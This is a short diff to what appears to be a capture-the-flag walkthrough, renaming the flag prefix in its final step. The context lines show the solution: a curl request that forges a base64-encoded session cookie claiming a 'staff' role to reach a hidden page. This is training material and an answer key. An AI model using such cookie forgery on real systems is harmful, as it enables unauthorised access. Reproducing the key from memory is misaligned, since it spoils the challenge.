@@ -9,5 +9,5 @@
    curl -s http://HOST:PORT/backstage-7f3a \
      -H "Cookie: session=$(printf '{"user": "visitor", "role": "staff"}' | base64 -w0)"
    ```
-5. The page prints your personal flag, `CYS{...}` (48 hex characters). Each participant's flag is
+5. The page prints your personal flag, `VIT{...}` (48 hex characters). Each participant's flag is
    different, so submit the one from your own instance.
